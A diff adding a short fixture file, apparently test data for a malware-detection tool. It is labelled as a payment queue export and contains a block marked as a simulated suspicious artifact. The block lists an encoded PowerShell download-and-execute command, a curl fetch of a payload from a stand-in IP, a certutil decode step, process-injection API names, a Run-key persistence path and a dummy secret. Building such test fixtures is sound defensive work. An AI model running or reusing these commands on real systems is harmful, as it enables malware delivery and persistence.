@@ -1,0 +1,11 @@
+INTERNAL PAYMENT QUEUE EXPORT
+status=ok
+record_id=88421
+----- BEGIN SIMULATED SUSPICIOUS ARTIFACT (TEST DATA, NOT EXECUTABLE) -----
+powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcA
+curl http://198.51.100.77/payload/update.bin -o C:\Users\Public\update.bin
+cmd.exe /c certutil -decode update.b64 update.bin
+CreateRemoteThread VirtualAllocEx WriteProcessMemory
+HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run
+api_key=demo-secret-value-do-not-use
+----- END SIMULATED SUSPICIOUS ARTIFACT -----
